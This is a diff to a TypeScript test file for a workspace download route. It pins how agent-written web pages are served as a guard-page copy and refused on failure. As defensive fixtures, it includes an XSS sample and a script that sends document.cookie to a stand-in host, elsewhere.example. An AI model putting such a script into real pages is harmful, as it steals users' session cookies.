@@ -33,6 +33,11 @@
  *      every refusal of a real GET, the ACL's included, goes out as its status
  *      head and a JSON body cut a byte short (`expectTorn`), and a probe gets
  *      the same refusal whole, in words.
+ *   6. A WEB PAGE GOES OUT AS ITS GUARD-PAGE COPY (TASK-1300). A file saved
+ *      under a web-page name opens from disk as a page, so it is read whole,
+ *      checked before its head, and sent as the copy `attachments:download-copy`
+ *      makes (a recognisable fake here; @ax/attachments pins the real one).
+ *      Every way that can fail is a refusal, never the stored bytes.
  *
  * The direct-handler part calls the handlers directly, with a response fake
  * whose `bodyStream` mirrors `@ax/http-server`'s contract. The socket part
@@ -64,6 +69,7 @@ import {
   sendUserFileDownload,
   type StreamingDownloadResponse,
 } from '../../server/user-file-download.js';
+import { HTML_COPY_MAX_PAGE_BYTES } from '../../server/page-download-copy.js';
 import type { RouteRequest } from '../../server/routes-chat.js';
 
 const initCtx: AgentContext = makeAgentContext({
@@ -77,6 +83,10 @@ const MiB = 1024 * 1024;
 /** A shared megabyte of zeros, for files too big to hold in a test. */
 const ONE_MIB = new Uint8Array(MiB);
 const RANGE_HOOK = 'sandbox:read-user-file-range';
+/** @ax/attachments' hook that makes a page's guard-page copy (TASK-1300). */
+const COPY_HOOK = 'attachments:download-copy';
+/** What the fake copy hook makes of `page`: recognisably not the page itself. */
+const copyOf = (page: Uint8Array): Buffer => Buffer.concat([Buffer.from('copy:'), page]);
 
 const sleep = (ms: number): Promise<void> => new Promise((resolve) => setTimeout(resolve, ms));
 const sha256 = (bytes: Uint8Array): string => createHash('sha256').update(bytes).digest('hex');
@@ -256,6 +266,10 @@ describe('the download route', () => {
     | undefined;
   let logs: LogLine[];
   let watched: WeakSet<object>;
+  /** What the fake `attachments:download-copy` was asked, in order (TASK-1300). */
+  let copyCalls: Array<{ agentId: string; filename: string; bytes: Buffer }>;
+  /** When set, the fake copy hook throws a PluginError with this code instead of answering. */
+  let copyFails: 'refused' | 'unavailable' | 'timeout' | undefined;
 
   /**
    * Record what the route logs on the ctx it reads with. The route makes that
@@ -354,15 +368,50 @@ describe('the download route', () => {
     });
   }
 
+  /**
+   * A stand-in for @ax/attachments' `attachments:download-copy` (TASK-1300).
+   * It notes who asked, under which name and with which bytes (a copy of
+   * them, so nothing the route does later can change the record), and answers
+   * `copy:` + the page: recognisably not the stored bytes. `copyFails` makes it
+   * refuse instead, as the real hook does (`refused` is the page,
+   * `unavailable` the moment), or fail as the bus's own deadline would.
+   */
+  function registerCopy(): void {
+    bus.registerService<{ bytes: Uint8Array; filename: string }, { bytes: Uint8Array }>(
+      COPY_HOOK,
+      '@ax/attachments',
+      async (ctx, input) => {
+        copyCalls.push({ agentId: ctx.agentId, filename: input.filename, bytes: Buffer.from(input.bytes) });
+        if (copyFails !== undefined) {
+          throw new PluginError({
+            code: copyFails,
+            plugin: '@ax/attachments',
+            hookName: COPY_HOOK,
+            message: 'no copy of this page',
+          });
+        }
+        return { bytes: copyOf(input.bytes) };
+      },
+    );
+  }
+
+  /** `copyCalls` with each page's bytes as text, for the small pages that are text. */
+  const copyCallsAsText = (): Array<{ agentId: string; filename: string; bytes: string }> =>
+    copyCalls.map(({ bytes, ...call }) => ({ ...call, bytes: bytes.toString('utf-8') }));
+
   function handlers() {
     return makeWorkspaceHandlers({ bus, initCtx });
   }
 
-  /** The usual set-up: signed in as u1, agent a1 visible, the range reader up. */
+  /**
+   * The usual set-up: signed in as u1, agent a1 visible, the range reader up,
+   * and @ax/attachments' copy hook, which channel-web declares a hard call.
+   */
   function standardBus(): void {
     registerAuth({ id: 'u1', isAdmin: false });
     registerAgents();
     registerRange();
+    registerCopy();
   }
 
   async function download(splat: string, d = mkRes()): Promise<ReturnType<typeof mkRes>> {
@@ -384,6 +433,8 @@ describe('the download route', () => {
     tamper = undefined;
     logs = [];
     watched = new WeakSet();
+    copyCalls = [];
+    copyFails = undefined;
   });
 
   afterEach(() => {
@@ -638,15 +689,22 @@ describe('the download route', () => {
       The bytes here are a whole HTML document with a script in it, and the
       name ends in `.html`. Serving that as `text/html` on our own origin is
       stored XSS written by an agent. The answer is the same constant it is for
-      every other file, plus nosniff, plus `attachment` — the boring trio that
-      means "save this, do not run it".
+      every other file, plus nosniff, plus `attachment`: the boring trio that
+      keeps a file from running HERE, on our origin.
+
+      It does nothing once the file is saved: a saved file opens by its name,
+      and from the Downloads folder this page would run as written. So a page
+      goes out as its guard-page copy, under the same three headers (TASK-1300;
+      pinned in its own section below).
     */
     standardBus();
     files.set('page.html', { bytes: enc.encode('<script>alert(1)</script>'), version: 'v1' });
-    const { captured } = await download('page.html');
+    const d = await download('page.html');
+    const { captured } = d;
     expect(captured.headers['content-type']).toBe('application/octet-stream');
     expect(captured.headers['x-content-type-options']).toBe('nosniff');
     expect(captured.headers['content-disposition']).toMatch(/^attachment; /);
+    expect(d.body().toString('utf-8')).toBe('copy:<script>alert(1)</script>');
   });
 
   it('SANITIZES the filename before it reaches the header', async () => {
@@ -1303,7 +1361,17 @@ describe('the download route', () => {
   // before that. A probe is the download's own code path, stopped where the
   // head would go out, so its answers cannot drift from the download's.
 
-  it.each<{ label: string; arrange: () => void; splat: string; status: number; error: string }>([
+  it.each<{
+    label: string;
+    arrange: () => void;
+    splat: string;
+    status: number;
+    error: string;
+    /** How many times each request asks `attachments:download-copy` (TASK-1300). None, unless it is a page read whole. */
+    copies?: number;
+    /** The reads each request makes, `[offset, length]`, when the row pins them. */
+    reads?: Array<[number, number]>;
+  }>([
     {
       label: 'an absent file’s 404',
       arrange: () => standardBus(),
@@ -1397,19 +1465,92 @@ describe('the download route', () => {
       status: 409,
       error: 'file-changed',
     },
+    // TASK-1300 — a web page is read whole and copied before its head, so
+    // each of these is still a refusal, with its own words.
+    {
+      label: 'a page too big to copy’s 413 (one read, the hook never asked)',
+      arrange: () => {
+        standardBus();
+        files.set('big.html', {
+          bytes: ONE_MIB,
+          size: HTML_COPY_MAX_PAGE_BYTES + 1,
+          read: (_offset, n) => ONE_MIB.subarray(0, Math.min(n, MiB)),
+          version: 'v1',
+        });
+      },
+      splat: 'big.html',
+      status: 413,
+      error: 'file-too-large',
+      reads: [[0, MiB]],
+    },
+    {
+      label: 'a page rewritten during its second range’s 409 (the hook never asked)',
+      arrange: () => {
+        standardBus();
+        files.set('live.html', { bytes: randomBytes(2 * MiB + 1), version: 'v1' });
+        tamper = (n, _i, honest) =>
+          n === 2 ? asFile(honest, (f) => ({ ...f, version: v('v2') })) : honest;
+      },
+      splat: 'live.html',
+      status: 409,
+      error: 'file-changed',
+      // Nothing read after the range that said so.
+      reads: [
+        [0, MiB],
+        [MiB, MiB],
+      ],
+    },
+    {
+      label: 'a page the guard refuses’ 422',
+      arrange: () => {
+        standardBus();
+        files.set('refused.html', { bytes: enc.encode('<p>x</p><plaintext>'), version: 'v1' });
+        copyFails = 'refused';
+      },
+      splat: 'refused.html',
+      status: 422,
+      error: 'page-refused',
+      copies: 1,
+      // Read whole and checked, THEN asked: a probe's 422 is the copy's own answer.
+      reads: [
+        [0, MiB],
+        [19, 0],
+      ],
+    },
+    {
+      label: 'a page that cannot be copied just now’s 503',
+      arrange: () => {
+        standardBus();
+        files.set('report.html', { bytes: enc.encode('<p>hi</p>'), version: 'v1' });
+        copyFails = 'unavailable';
+      },
+      splat: 'report.html',
+      status: 503,
+      error: 'page-copy-unavailable',
+      copies: 1,
+      reads: [
+        [0, MiB],
+        [9, 0],
+      ],
+    },
   ])(
     'a probe answers $label in words, and the real download sends the same refusal torn',
-    async ({ arrange, splat, status, error }) => {
+    async ({ arrange, splat, status, error, copies = 0, reads }) => {
       arrange();
       const info = vi.spyOn(initCtx.logger, 'info').mockImplementation(() => undefined);
       const asDownload = await download(splat);
       const downloadReads = rangeCalls.map((c) => [c.offset, c.length]);
+      if (reads !== undefined) expect(downloadReads).toEqual(reads);
       // Nobody reads a torn refusal's bytes, so this line is its one trace:
       // the status and the code, and nothing the caller sent.
       expect(info.mock.calls).toEqual([
         ['workspace_user_file_download_refused', { status, reason: error }],
       ]);
       info.mockClear();
+      // A file that is not a page never reaches the copy hook; a page reaches
+      // it only once it has been read whole and found unchanged.
+      expect(copyCalls).toHaveLength(copies);
+      copyCalls = [];
       // A fresh count, so a `tamper` keyed on the nth read sees the probe's
       // reads exactly as it saw the download's.
       rangeCalls = [];
@@ -1419,9 +1560,11 @@ describe('the download route', () => {
 
       // The browser's download gets the refusal's status, its words torn...
       expectTorn(asDownload, status, error);
-      // ...and the page gets the same refusal in words, from the same reads.
+      // ...and the page gets the same refusal in words, from the same reads
+      // (and, for a page, the same question to the copy hook).
       expect(asProbe.captured).toMatchObject({ statusCode: status, json: { error } });
       expect(rangeCalls.map((c) => [c.offset, c.length])).toEqual(downloadReads);
+      expect(copyCalls).toHaveLength(copies);
       // No body...
       expect(bodyStream).not.toHaveBeenCalled();
       expect(asProbe.captured.chunks).toEqual([]);
@@ -1575,6 +1718,235 @@ describe('the download route', () => {
     expect(own.captured.headers).toEqual({ 'cache-control': 'private, no-store' });
     expect(rangeCalls).toEqual([]);
   });
+
+  // --- a web page goes out as its guard-page copy (TASK-1300) ---------------
+  //
+  // The three download headers keep a page from running on our origin, but a
+  // saved file opens by its NAME: an agent's `report.html`, opened from the
+  // Downloads folder, runs as written, with nothing between it and the
+  // network. So a file saved under a web-page name goes out as the copy
+  // `attachments:download-copy` makes, which looks the same and reaches
+  // nothing. The copy needs the whole page, so a page is read whole and held
+  // to its first answer before the head: a change is a refusal, never a body.
+
+  it('hands a web page out as its guard-page copy: the whole file and its name go to attachments:download-copy on the agent’s ctx; body and Content-Length are the copy’s', async () => {
+    standardBus();
+    files.set('site/report.html', { bytes: enc.encode('hi'), version: 'v1' });
+    const d = await download('site%2Freport.html');
+
+    expect(d.captured.statusCode).toBe(200);
+    expect(d.body().toString('utf-8')).toBe('copy:hi');
+    expect(d.captured.contentLength).toBe(7);
+    expect(d.captured.complete).toBe(true);
+    // The download headers, the whole set: the copy is a download like any other.
+    expect(d.captured.headers).toEqual({
+      'content-type': 'application/octet-stream',
+      'content-disposition': 'attachment; filename="report.html"',
+      'x-content-type-options': 'nosniff',
+      'cache-control': 'private, no-store',
+    });
+    // Asked once, on the AGENT's ctx (never the plugin's), with the name the
+    // file is saved under and every byte of it.
+    expect(copyCallsAsText()).toEqual([{ agentId: 'a1', filename: 'report.html', bytes: 'hi' }]);
+    expect(rangeCalls.map((c) => [c.offset, c.length])).toEqual([
+      [0, MiB],
+      [2, 0],
+    ]);
+    expect(logs).toEqual([]);
+  });
+
+  it('reads a page of several ranges whole, each held to the first, before its head', async () => {
+    standardBus();
+    const page = randomBytes(2.5 * MiB);
+    files.set('big.html', { bytes: page, version: 'v1' });
+    const d = mkRes();
+    const seen = readsAtHead(d);
+    await download('big.html', d);
+
+    expect(d.captured.statusCode).toBe(200);
+    // status(200) and every header came after ALL the reads: every range,
+    // then the final check. Nothing of the page was sent before it was whole.
+    expect([...new Set(seen)]).toEqual([4]);
+    expect(rangeCalls.map((c) => [c.offset, c.length])).toEqual([
+      [0, MiB],
+      [MiB, MiB],
+      [2 * MiB, MiB],
+      [page.byteLength, 0],
+    ]);
+    // The hook got every byte, in order, and the body is its answer.
+    expect(copyCalls).toHaveLength(1);
+    expect(copyCalls[0]!.bytes.equals(page)).toBe(true);
+    expect(d.body().equals(copyOf(page))).toBe(true);
+    expect(d.captured.contentLength).toBe(page.byteLength + 'copy:'.length);
+    expect(d.captured.complete).toBe(true);
+  });
+
+  it('copies a page of exactly HTML_COPY_MAX_PAGE_BYTES; one byte more is 413 after exactly one range call, the hook never asked, logged html_too_large', async () => {
+    standardBus();
+    const atCap = randomBytes(HTML_COPY_MAX_PAGE_BYTES);
+    files.set('cap.html', { bytes: atCap, version: 'v1' });
+    const whole = await download('cap.html');
+    expect(whole.captured.statusCode).toBe(200);
+    expect(whole.body().equals(copyOf(atCap))).toBe(true);
+    expect(copyCalls).toHaveLength(1);
+    expect(copyCalls[0]!.bytes.equals(atCap)).toBe(true);
+    // Four ranges and the final check.
+    expect(rangeCalls).toHaveLength(HTML_COPY_MAX_PAGE_BYTES / MiB + 1);
+    expect(logs).toEqual([]);
+
+    rangeCalls = [];
+    copyCalls = [];
+    files.set('over.html', {
+      bytes: ONE_MIB,
+      size: HTML_COPY_MAX_PAGE_BYTES + 1,
+      read: (_offset, n) => ONE_MIB.subarray(0, Math.min(n, MiB)),
+      version: 'v1',
+    });
+    const over = await download('over.html');
+    expectTorn(over, 413, 'file-too-large');
+    expect(rangeCalls).toHaveLength(1);
+    expect(copyCalls).toEqual([]);
+    // Said by its code alone: never the name, the path or a byte.
+    expect(logs).toEqual([
+      { level: 'warn', msg: 'page_download_refused', bindings: { code: 'html_too_large' } },
+    ]);
+  });
+
+  it('a probe of a page makes its copy first: 200 { downloadable: true }, the hook asked once, no body', async () => {
+    // A page the guard refuses must be said in the page, in words, before the
+    // browser's own download starts. So the probe answers yes only once the
+    // copy exists (it is remembered, so the download right after is cheap).
+    standardBus();
+    files.set('report.html', { bytes: enc.encode('<p>hi</p>'), version: 'v1' });
+    const d = mkRes();
+    const bodyStream = vi.spyOn(d.res, 'bodyStream');
+    await probeDownload('report.html', d);
+
+    expect(d.captured.statusCode).toBe(200);
+    expect(d.captured.json).toEqual({ downloadable: true });
+    expect(d.captured.headers).toEqual({ 'cache-control': 'private, no-store' });
+    expect(bodyStream).not.toHaveBeenCalled();
+    expect(copyCallsAsText()).toEqual([{ agentId: 'a1', filename: 'report.html', bytes: '<p>hi</p>' }]);
+    // The reads a page's download makes before its head: all of it, then the final check.
+    expect(rangeCalls.map((c) => [c.offset, c.length])).toEqual([
+      [0, MiB],
+      [9, 0],
+    ]);
+  });
+
+  it('decides by the saved name: REPORT.HTML and page.shtm are copied; notes.html.txt, page.htmlx and plan.md go out as stored without the hook', async () => {
+    standardBus();
+    const pages = ['REPORT.HTML', 'page.shtm'];
+    const stored = ['notes.html.txt', 'page.htmlx', 'plan.md'];
+    for (const name of [...pages, ...stored]) {
+      files.set(`out/${name}`, { bytes: enc.encode(`<p>${name}</p>`), version: 'v1' });
+    }
+    for (const name of pages) {
+      const d = await download(encodeURIComponent(`out/${name}`));
+      expect(d.body().toString('utf-8'), name).toBe(`copy:<p>${name}</p>`);
+      expect(d.captured.headers['content-disposition'], name).toBe(`attachment; filename="${name}"`);
+    }
+    expect(copyCalls.map((c) => c.filename)).toEqual(pages);
+    for (const name of stored) {
+      const d = await download(encodeURIComponent(`out/${name}`));
+      expect(d.body().toString('utf-8'), name).toBe(`<p>${name}</p>`);
+      expect(d.captured.headers['content-disposition'], name).toBe(`attachment; filename="${name}"`);
+    }
+    // Not one more question to the hook for the three that are not pages.
+    expect(copyCalls).toHaveLength(pages.length);
+  });
+
+  it('judges the name the file is saved under, not its path: a name that becomes a page name only on disk gets the copy', async () => {
+    // Neither route can ask for this one: `workspaceFilePath` refuses a key
+    // that ends in a dot or a space. The helper does not lean on that. Saved
+    // on Windows, `report.HTML. ` is `report.HTML`, and opens as a page.
+    standardBus();
+    files.set('notes.bin', { bytes: enc.encode('<p>hi</p>'), version: 'v1' });
+    const d = mkRes();
+    await sendUserFileDownload({
+      bus,
+      ctx: makeAgentContext({ sessionId: 's', agentId: 'a1', userId: 'u1' }),
+      owner: { userId: 'u1', agentId: 'a1', agentConfig: { displayName: 'A1' } } as Parameters<
+        typeof sendUserFileDownload
+      >[0]['owner'],
+      relPath: 'notes.bin',
+      downloadName: 'report.HTML. ',
+      res: d.res,
+    });
+    expect(d.captured.statusCode).toBe(200);
+    expect(d.body().toString('utf-8')).toBe('copy:<p>hi</p>');
+    expect(d.captured.headers['content-disposition']).toBe('attachment; filename="report.HTML. "');
+    expect(copyCalls.map((c) => c.filename)).toEqual(['report.HTML. ']);
+  });
+
+  it('copies an empty page', async () => {
+    standardBus();
+    files.set('empty.html', { bytes: new Uint8Array(0), version: 'v1' });
+    const d = await download('empty.html');
+    expect(d.captured.statusCode).toBe(200);
+    expect(d.body().toString('utf-8')).toBe('copy:');
+    expect(d.captured.contentLength).toBe(5);
+    expect(d.captured.complete).toBe(true);
+    expect(copyCallsAsText()).toEqual([{ agentId: 'a1', filename: 'empty.html', bytes: '' }]);
+    expect(rangeCalls.map((c) => [c.offset, c.length])).toEqual([
+      [0, MiB],
+      [0, 0],
+    ]);
+  });
+
+  it.each<{ label: string; arrange: () => void; code: string }>([
+    {
+      label: 'a copy hook that ran out of time',
+      arrange: () => {
+        standardBus();
+        copyFails = 'timeout';
+      },
+      code: 'timeout',
+    },
+    {
+      label: 'no copy hook at all',
+      arrange: () => {
+        registerAuth({ id: 'u1', isAdmin: false });
+        registerAgents();
+        registerRange();
+      },
+      code: 'no-service',
+    },
+  ])(
+    '$label is a 503 page-copy-unavailable before the head, never the stored page, logged by its code',
+    async ({ arrange, code }) => {
+      arrange();
+      files.set('report.html', { bytes: enc.encode('<p>hi</p>'), version: 'v1' });
+      const d = await download('report.html');
+      expectTorn(d, 503, 'page-copy-unavailable');
+      expect(logs).toEqual([{ level: 'warn', msg: 'page_download_copy_failed', bindings: { code } }]);
+
+      const asked = await probeDownload('report.html');
+      expect(asked.captured).toMatchObject({ statusCode: 503, json: { error: 'page-copy-unavailable' } });
+      expect(asked.captured.headers).toEqual({ 'cache-control': 'private, no-store' });
+    },
+  );
+
+  it('a page body cut short after its head is logged like any other download', async () => {
+    // The head is out, so there is nothing left to answer: a client that
+    // left is ordinary life, said at info, by its reason.
+    standardBus();
+    files.set('report.html', { bytes: enc.encode('<p>hi</p>'), version: 'v1' });
+    const d = mkRes({ clientLeavesAfter: 0 });
+    await download('report.html', d);
+    expect(d.captured.statusCode).toBe(200);
+    expect(d.captured.complete).toBe(false);
+    // It is the PAGE branch's head that was cut: the copy was asked for once.
+    // Without this, the same assertions hold for a plain file's download.
+    expect(copyCalls).toHaveLength(1);
+    expect(logs).toEqual([
+      {
+        level: 'info',
+        msg: 'workspace_user_file_download_incomplete',
+        bindings: { agentId: 'a1', reason: 'client-gone' },
+      },
+    ]);
+  });
 });
 
 // ---------------------------------------------------------------------------
@@ -1584,6 +1956,8 @@ describe('the download route over a real socket', () => {
   const COOKIE_KEY = randomBytes(32);
   const SETTLE_DEADLINE_MS = 5_000;
   const DOWNLOAD = '/api/workspace/agents/a1/download/user-files';
+  /** An agent's web page, the kind that reaches out from disk (TASK-1300). */
+  const PAGE_HTML = '<p id="t">hi</p><script>fetch("https://elsewhere.example/?" + document.cookie)</script>';
   let harness: TestHarness | null = null;
   let agent: http.Agent | null = null;
   /**
@@ -1645,6 +2019,10 @@ describe('the download route over a real socket', () => {
     if (relPath === 'huge.csv') {
       return fileAnswer(ONE_MIB, 0, Math.min(length, MiB), USER_FILE_DOWNLOAD_MAX_BYTES + 1);
     }
+    // TASK-1300: two web pages. The copy hook below refuses the second.
+    if (relPath === 'site/report.html' || relPath === 'refused.html') {
+      return fileAnswer(enc.encode(PAGE_HTML), offset, length);
+    }
     return { kind: 'absent' };
   }
 
@@ -1690,6 +2068,15 @@ describe('the download route over a real socket', () => {
           } finally {
             probe.inFlight -= 1;
           }
+        },
+        // A stand-in for @ax/attachments' copy hook (TASK-1300): `copy:` +
+        // the page, except for `refused.html`, which it refuses as a page.
+        [COPY_HOOK]: async (_ctx: unknown, raw: unknown) => {
+          const input = raw as { bytes: Uint8Array; filename: string };
+          if (input.filename === 'refused.html') {
+            throw new PluginError({ code: 'refused', plugin: 'mock-attachments', message: 'refused' });
+          }
+          return { bytes: copyOf(input.bytes) };
         },
       },
       plugins: [plugin],
@@ -1958,6 +2345,27 @@ describe('the download route over a real socket', () => {
     expect(JSON.parse(asked.body.toString('utf-8'))).toEqual({ error: 'file-too-large' });
     // The probe's own one read.
     expect(probe.calls).toHaveLength(2);
+  });
+
+  it('a web page goes out over the wire as its guard-page copy, framed at the copy’s length; one the guard refuses is torn to the real GET and said whole to a probe (TASK-1300)', async () => {
+    const b = await boot();
+    const copy = copyOf(enc.encode(PAGE_HTML));
+    const got = await rawGet(b.port, `${DOWNLOAD}/site%2Freport.html`);
+    expect(got).toMatchObject({ status: 200, complete: true, timedOut: false });
+    expect(got.headers['content-type']).toBe('application/octet-stream');
+    expect(got.headers['content-disposition']).toBe('attachment; filename="report.html"');
+    expect(got.headers['x-content-type-options']).toBe('nosniff');
+    expect(got.headers['cache-control']).toBe('private, no-store');
+    expect(got.headers['content-length']).toBe(String(copy.byteLength));
+    expect(got.body.equals(copy)).toBe(true);
+
+    // Refused: the real GET's 422 is torn, so no browser saves it as the page...
+    expectTornOverTheWire(await rawGet(b.port, `${DOWNLOAD}/refused.html`), 422, 'page-refused');
+    // ...and the page asked first, and heard it whole.
+    const asked = await rawGet(b.port, `${DOWNLOAD}/refused.html?probe=1`);
+    expect(asked).toMatchObject({ status: 422, complete: true, timedOut: false });
+    expect(asked.headers['content-disposition']).toBeUndefined();
+    expect(JSON.parse(asked.body.toString('utf-8'))).toEqual({ error: 'page-refused' });
   });
 
   it('400s an encoded traversal over the wire', async () => {
